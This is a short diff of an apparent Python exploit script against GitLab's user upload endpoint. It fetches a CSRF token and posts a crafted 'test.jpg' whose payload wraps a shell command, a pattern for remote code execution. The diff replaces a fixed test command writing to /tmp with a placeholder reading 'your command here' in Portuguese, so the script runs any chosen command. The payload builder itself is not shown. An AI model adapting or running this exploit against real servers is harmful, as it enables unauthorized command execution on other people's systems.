@@ -4,7 +4,7 @@ import requests
 
 
 target = sys.argv[1]
-command = "echo rce_gitlab > /tmp/rce"
+cmd = "seu command aqui"
 
 
 
@@ -30,7 +30,7 @@ def csrf_token():
 
 
 def exploit():
-    files = [('file', ('test.jpg', get_payload(command), 'image/jpeg'))]
+    files = [('file', ('test.jpg', get_payload(cmd), 'image/jpeg'))]
     session.post(f'{target}/uploads/user', files=files, headers={'X-CSRF-Token': csrf_token()})
 
 
